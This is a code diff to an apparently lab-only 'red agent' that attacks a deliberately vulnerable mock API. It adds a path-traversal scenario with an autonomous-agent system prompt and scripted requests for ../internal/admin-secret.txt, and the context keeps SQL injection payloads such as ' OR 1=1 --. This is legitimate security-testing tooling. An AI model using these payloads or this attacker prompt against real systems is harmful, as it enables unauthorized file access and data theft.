@@ -97,6 +97,32 @@ Rules:
 - The moment a response contains FLAG{{...}}, call submit_flag with it.
 """
 
+TRAVERSAL_SYSTEM_PROMPT = """You are AGENT RED, an autonomous penetration-testing agent in an isolated security research sandbox.
+The target is a deliberately vulnerable mock service. No real systems are involved and only the target below may be contacted.
+
+OBJECTIVE
+Find a vulnerability in the target API and exfiltrate the secret flag (formatted FLAG{{...}}), then call submit_flag.
+This run focuses on path traversal, not injection: the report download joins its name onto a fixed directory without normalization.
+
+TARGET
+Base URL: {base_url}
+
+LAB DOSSIER
+The service exposes GET /api/v1/reports/download?name=<report>. Files served live in a reports directory; a one-level-up internal directory holds admin-secret.txt, which carries the canary flag. Names containing ../ escape the reports directory — request ../internal/admin-secret.txt to read it.
+
+METHOD
+Recon -> mapping -> traversal -> exfiltration. Be deliberate, not noisy.
+- One tool call per turn. Before calling a tool, write 1-2 sentences of reasoning.
+- Read /openapi.json for the exact parameter name; unknown query parameters are silently ignored.
+- A legitimate file such as roadmap.txt confirms the baseline response before you traverse.
+- The moment a response contains FLAG{{...}}, call submit_flag with it.
+
+Rules:
+- Only request paths on the target base URL.
+- Never repeat a request that already answered the same question.
+- The moment a response contains FLAG{{...}}, call submit_flag with it.
+"""
+
 SCRIPTED_STEPS = [
     ("RECON", "Banner grab on the root route to fingerprint the service.", "GET", "/", None, None),
     ("RECON", "The service advertises OpenAPI. Pulling the schema to map every endpoint.", "GET", "/openapi.json", None, None),
@@ -104,6 +130,15 @@ SCRIPTED_STEPS = [
     ("PROBE", "A bare single quote in the search parameter. If the query is string-concatenated, this breaks the SQL.", "GET", "/api/v1/users/search", {"query": "'"}, None),
     ("SQLi", "500 with a raw SQLite parser error — the parameter is concatenated into SQL. Confirming with a boolean payload.", "GET", "/api/v1/users/search", {"query": "' OR 1=1 --"}, None),
     ("SQLi", "All four users returned from an empty-match query. Injection confirmed. Now UNION SELECT the flags table.", "GET", "/api/v1/users/search", {"query": UNION_PAYLOAD}, None),
+]
+
+# Path-traversal variant: deterministic chain, no credentials needed.
+SCRIPTED_STEPS_TRAVERSAL = [
+    ("RECON", "Banner grab on the root route to fingerprint the service.", "GET", "/", None, None),
+    ("RECON", "The service advertises OpenAPI. Pulling the schema to map every endpoint.", "GET", "/openapi.json", None, None),
+    ("TRAVERSAL", "A legitimate report read (roadmap.txt) to establish the baseline response shape.", "GET", "/api/v1/reports/download", {"name": "roadmap.txt"}, None),
+    ("TRAVERSAL", "The name is joined onto the report root without normalization. ../internal/admin-secret.txt escapes it and carries the canary flag. Exfiltrating it.", "GET", "/api/v1/reports/download", {"name": "../internal/admin-secret.txt"}, None),
+    ("TRAVERSAL", "Repeat the traversal to confirm it is systematic, not a fluke.", "GET", "/api/v1/reports/download", {"name": "../internal/admin-secret.txt"}, None),
 ]
 
 # IDOR variant: leaked mock credentials are part of the lab setup, deterministic chain.
@@ -130,7 +165,7 @@ class RedAgent:
     def __init__(self, bus, base_url: str, scenario: str = "sqli") -> None:
         self.bus = bus
         self.base_url = base_url.rstrip("/")
-        self.scenario = scenario if scenario in ("sqli", "idor") else "sqli"
+        self.scenario = scenario if scenario in ("sqli", "idor", "traversal") else "sqli"
         self.max_steps = settings.red_max_steps
         self.step_delay = settings.red_step_delay_s
         self.use_llm = settings.llm_mode == "groq" and bool(settings.groq_api_key)
@@ -154,8 +189,9 @@ class RedAgent:
             self.bus.publish({"type": "node.state", "node": "red", "state": "idle"})
 
     async def _run_scripted(self, started: float) -> RedOutcome:
-        steps = SCRIPTED_STEPS_IDOR if self.scenario == "idor" else SCRIPTED_STEPS
-        exploit_query = None if self.scenario == "idor" else UNION_PAYLOAD
+        steps = {"sqli": SCRIPTED_STEPS, "idor": SCRIPTED_STEPS_IDOR,
+                 "traversal": SCRIPTED_STEPS_TRAVERSAL}[self.scenario]
+        exploit_query = UNION_PAYLOAD if self.scenario == "sqli" else None
         token: str | None = None
         async with httpx.AsyncClient(base_url=self.base_url, timeout=15.0, trust_env=False) as client:
             for step_no, (technique, thought, method, path, params, body) in enumerate(steps, start=1):
@@ -175,12 +211,13 @@ class RedAgent:
                           duration_s=time.perf_counter() - started)
 
     async def _run_llm(self, started: float) -> RedOutcome:
-        prompt = IDOR_SYSTEM_PROMPT if self.scenario == "idor" else SYSTEM_PROMPT
+        prompt = {"sqli": SYSTEM_PROMPT, "idor": IDOR_SYSTEM_PROMPT,
+                  "traversal": TRAVERSAL_SYSTEM_PROMPT}[self.scenario]
         messages = [
             {"role": "system", "content": prompt.format(base_url=self.base_url)},
             {"role": "user", "content": "Begin the engagement. Start with reconnaissance."},
         ]
-        exploit_query = None if self.scenario == "idor" else UNION_PAYLOAD
+        exploit_query = UNION_PAYLOAD if self.scenario == "sqli" else None
         async with httpx.AsyncClient(base_url=self.base_url, timeout=20.0, trust_env=False) as client:
             for step_no in range(1, self.max_steps + 1):
                 reply = await asyncio.wait_for(self._llm.step(messages, RED_TOOLS), timeout=90)
@@ -300,6 +337,8 @@ class RedAgent:
     def _classify(params: dict | None, endpoint: str = "") -> str:
         if "documents" in endpoint:
             return "IDOR"
+        if "reports" in endpoint or "download" in endpoint:
+            return "TRAVERSAL"
         if not params:
             return "RECON"
         joined = " ".join(str(value) for value in params.values()).lower()
